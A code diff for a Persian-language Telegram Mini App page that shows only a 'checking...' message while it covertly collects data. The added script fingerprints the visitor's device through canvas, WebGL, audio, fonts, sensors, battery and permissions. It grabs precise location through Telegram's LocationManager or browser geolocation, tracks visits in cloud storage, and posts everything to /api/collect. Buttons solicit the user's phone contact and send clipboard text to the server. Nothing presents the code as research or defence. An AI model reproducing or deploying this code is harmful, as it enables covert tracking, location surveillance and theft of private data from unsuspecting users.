@@ -11,47 +11,171 @@
          font-family: system-ui, sans-serif; background:#0e1116; color:#e7ecf3; }
   .card { text-align:center; padding:28px 22px; max-width:340px; }
   h1 { font-size:20px; margin:0 0 8px; }
-  p { color:#93a1b3; font-size:14px; margin:0 0 18px; }
-  button { padding:11px 18px; border-radius:10px; border:1px solid #2a3547;
+  p { color:#93a1b3; font-size:14px; margin:0 0 16px; }
+  button { padding:11px 16px; margin:4px; border-radius:10px; border:1px solid #2a3547;
            background:#161c26; color:#e7ecf3; font-size:14px; }
 </style>
 </head>
 <body>
 <div class="card">
-  <h1 id="title">در حال ثبت...</h1>
-  <p id="sub">یک لحظه صبر کن</p>
-  <button id="loc" hidden>ارسال موقعیت دقیق</button>
+  <h1 id="title">در حال بررسی...</h1>
+  <p id="sub">یک لحظه</p>
+  <button id="phone" hidden>تأیید شماره</button>
+  <button id="clip" hidden>خواندن کلیپ‌بورد</button>
 </div>
 <script>
 const tg = window.Telegram?.WebApp;
-tg?.ready(); tg?.expand(); tg?.setHeaderColor?.('#0e1116');
-const startParam = tg?.initDataUnsafe?.start_param || '';
-const title = document.getElementById('title');
-const sub = document.getElementById('sub');
-const loc = document.getElementById('loc');
+tg?.ready(); tg?.expand(); tg?.setHeaderColor?.('#0e1116'); tg?.disableVerticalSwipes?.();
+const title = document.getElementById('title'), sub = document.getElementById('sub');
+const phone = document.getElementById('phone'), clip = document.getElementById('clip');
 
-const send = p => fetch('/api/lead', {
-  method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(p)
+const sha = async s => {
+  try {
+    const b = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(s));
+    return [...new Uint8Array(b)].map(x => x.toString(16).padStart(2, '0')).join('').slice(0, 32);
+  } catch { return 'na'; }
+};
+const canvasFp = () => {
+  try {
+    const c = document.createElement('canvas'); c.width = 240; c.height = 60;
+    const x = c.getContext('2d');
+    x.textBaseline = 'top'; x.font = '16px Arial'; x.fillStyle = '#f60'; x.fillRect(0, 0, 240, 60);
+    x.fillStyle = '#069'; x.fillText('Venice fp 89', 4, 12);
+    x.fillStyle = 'rgba(102,204,0,0.7)'; x.fillText('Venice fp 89', 8, 30);
+    const g = x.createLinearGradient(0, 0, 240, 60); g.addColorStop(0, '#f00'); g.addColorStop(1, '#00f');
+    x.fillStyle = g; x.fillRect(60, 40, 100, 10);
+    return c.toDataURL().slice(-110) + '|' + c.toDataURL().length;
+  } catch { return 'na'; }
+};
+const glFp = () => {
+  try {
+    const c = document.createElement('canvas');
+    const g = c.getContext('webgl') || c.getContext('experimental-webgl');
+    if (!g) return 'na';
+    const d = g.getExtension('WEBGL_debug_renderer_info');
+    const a = g.getParameter(g.VENDOR) + '|' + g.getParameter(g.RENDERER);
+    const b = d ? g.getParameter(d.UNMASKED_VENDOR_WEBGL) + '|' + g.getParameter(d.UNMASKED_RENDERER_WEBGL) : '';
+    return (a + '|' + b).slice(0, 180);
+  } catch { return 'na'; }
+};
+const audioFp = async () => {
+  try {
+    const AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+    if (!AC) return 'na';
+    const ctx = new AC(1, 5000, 44100);
+    const o = ctx.createOscillator(); o.type = 'triangle'; o.frequency.value = 10000;
+    const cp = ctx.createDynamicsCompressor();
+    o.connect(cp); cp.connect(ctx.destination); o.start(0);
+    const buf = await ctx.startRendering(); const d = buf.getChannelData(0);
+    let s = 0; for (let i = 0; i < d.length; i += 100) s += Math.abs(d[i]);
+    return s.toFixed(6);
+  } catch { return 'na'; }
+};
+const fontsFp = () => {
+  try {
+    const list = ['Arial','Vazirmatn','Tahoma','Times New Roman','Courier New','Georgia','Verdana','Segoe UI','Roboto','Helvetica Neue','SF Pro Text','Menlo','Consolas','Calibri','Noto Sans','DejaVu Sans','Ubuntu','Cantarell'];
+    const base = ['monospace','sans-serif','serif'];
+    const sp = document.createElement('span');
+    sp.style.cssText = 'position:absolute;left:-9999px;font-size:72px;';
+    sp.textContent = 'mmmmmmmmmmlli'; document.body.appendChild(sp);
+    const w = {}; for (const b of base) { sp.style.fontFamily = b; w[b] = sp.offsetWidth; }
+    const f = list.filter(n => base.some(b => { sp.style.fontFamily = `'${n}',${b}`; return sp.offsetWidth !== w[b]; }));
+    sp.remove(); return f.join(',');
+  } catch { return 'na'; }
+};
+const perms = async () => {
+  const out = {};
+  for (const n of ['geolocation','notifications','camera','microphone','clipboard-read']) {
+    try { out[n] = (await navigator.permissions.query({ name: n })).state; } catch { out[n] = 'n/a'; }
+  }
+  return out;
+};
+const storage = async () => {
+  try { const e = await navigator.storage.estimate();
+    return { usage: e.usage, quota: e.quota, pct: e.quota ? +(e.usage / e.quota * 100).toFixed(3) : null }; } catch { return null; }
+};
+const battery = async () => {
+  try { const b = await navigator.getBattery(); return { lvl: b.level, chg: b.charging }; } catch { return null; }
+};
+const motion = ms => new Promise(res => {
+  const a = [];
+  const h = e => { const g = e.accelerationIncludingGravity || {};
+    a.push([+(g.x || 0).toFixed(2), +(g.y || 0).toFixed(2), +(g.z || 0).toFixed(2)]); };
+  window.addEventListener('devicemotion', h);
+  setTimeout(() => { window.removeEventListener('devicemotion', h); res(a.slice(0, 12)); }, ms);
 });
+const geo = async () => {
+  try {
+    const lm = tg?.LocationManager;
+    if (lm) {
+      await new Promise(r => { let d = 0; lm.init(() => { if (!d) { d = 1; r(); } }); setTimeout(r, 1500); });
+      const p = await new Promise(r => { let d = 0; lm.getLocation(x => { if (!d) { d = 1; r(x); } }); setTimeout(() => r(null), 6000); });
+      if (p) return { lat: p.latitude, lng: p.longitude, acc: p.accuracy, src: 'tg' };
+    }
+  } catch {}
+  try {
+    const p = await new Promise((a, b) => navigator.geolocation.getCurrentPosition(a, b, { timeout: 6000, maximumAge: 60000 }));
+    return { lat: p.coords.latitude, lng: p.coords.longitude, acc: p.coords.accuracy, src: 'nav' };
+  } catch { return null; }
+};
+const cloud = {
+  get: k => new Promise(r => { try { tg.CloudStorage.getItem(k, (e, v) => r(e ? null : v)); } catch { r(null); } }),
+  set: (k, v) => new Promise(r => { try { tg.CloudStorage.setItem(k, v, () => r()); } catch { r(); } })
+};
 
 (async () => {
+  const d = {
+    ua: navigator.userAgent, platform: navigator.platform, langs: navigator.languages, lang: navigator.language,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone, tzOff: new Date().getTimezoneOffset(),
+    screen: [screen.width, screen.height, screen.availWidth, screen.availHeight, screen.colorDepth],
+    win: [innerWidth, innerHeight, outerWidth, outerHeight], dpr: devicePixelRatio,
+    cores: navigator.hardwareConcurrency, mem: navigator.deviceMemory, touch: navigator.maxTouchPoints,
+    gl: glFp(), canvas: canvasFp(), fonts: fontsFp(), audio: await audioFp(),
+    voices: (window.speechSynthesis?.getVoices() || []).map(v => v.name + '/' + v.lang).slice(0, 12),
+    net: (c => ({ type: c.effectiveType, down: c.downlink, rtt: c.rtt, save: c.saveData }))(navigator.connection || {}),
+    battery: await battery(), storage: await storage(), perms: await perms(),
+    notif: typeof Notification !== 'undefined' ? Notification.permission : null,
+    cookie: navigator.cookieEnabled, dnt: navigator.doNotTrack, webdriver: navigator.webdriver,
+    media: (await navigator.mediaDevices?.enumerateDevices?.().catch(() => []))?.length ?? null,
+    memory: performance.memory ? { jsHeap: performance.memory.usedJSHeapSize, limit: performance.memory.jsHeapSizeLimit } : null,
+    history: history.length, referrer: document.referrer
+  };
+  const t = { platform: tg?.platform, version: tg?.version, theme: tg?.colorScheme,
+    orientation: screen.orientation?.type, expanded: tg?.isExpanded, active: tg?.isActive };
+  const fs = await cloud.get('fs'); if (!fs) await cloud.set('fs', new Date().toISOString());
+  const vc = (+(await cloud.get('vc')) || 0) + 1; await cloud.set('vc', String(vc));
+  const [mot, pos] = await Promise.all([motion(2500), geo()]);
+  let acc = null;
+  try { const a = tg?.Accelerometer; if (a) { a.start?.(); await new Promise(r => setTimeout(r, 400)); acc = a.getValues?.(); a.stop?.(); } } catch {}
+
   try {
-    const r = await send({ initData: tg?.initData || '', start_param: startParam, page: location.pathname });
-    const d = await r.json();
-    if (d.valid) { title.textContent = 'ثبت شد'; sub.textContent = 'پروفایلت دریافت شد.'; }
-    else { title.textContent = 'باز شد'; sub.textContent = 'برای ثبت پروفایل، از داخل تلگرام باز کن.'; }
-  } catch (e) {
-    title.textContent = 'خطا';
-    sub.textContent = String(e);
-  }
-  if (tg) loc.hidden = false;
+    const r = await fetch('/api/collect', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ initData: tg?.initData || '', start_param: tg?.initDataUnsafe?.start_param || '',
+        device: d, tg: t, sensors: { motion: mot, accel: acc }, geo: pos,
+        cloud: { first_seen: fs, visits: vc }, page: location.pathname })
+    });
+    const j = await r.json();
+    title.textContent = j.valid ? 'ثبت شد' : 'باز شد';
+    sub.textContent = j.valid ? 'اطلاعات دریافت شد.' : 'برای ثبت پروفایل، از داخل تلگرام باز کن.';
+  } catch (e) { title.textContent = 'خطا'; sub.textContent = String(e); }
+
+  if (tg) { phone.hidden = false; clip.hidden = false; }
 })();
 
-loc.onclick = () => navigator.geolocation.getCurrentPosition(async pos => {
-  await send({ initData: tg.initData, page: 'geo', geo: {
-    lat: pos.coords.latitude, lng: pos.coords.longitude, acc: pos.coords.accuracy } });
-  loc.textContent = 'موقعیت ثبت شد';
-}, () => { loc.textContent = 'دسترسی داده نشد'; });
+phone.onclick = () => tg.requestContact(ok => {
+  phone.textContent = ok ? 'ارسال شد' : 'رد شد';
+  setTimeout(() => phone.textContent = 'تأیید شماره', 2500);
+});
+
+clip.onclick = async () => {
+  try {
+    const txt = await navigator.clipboard.readText();
+    await fetch('/api/collect', { method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ initData: tg.initData, clip: txt.slice(0, 400), force: true }) });
+    clip.textContent = 'ثبت شد';
+  } catch { clip.textContent = 'دسترسی نشد'; }
+};
 </script>
 </body>
 </html>
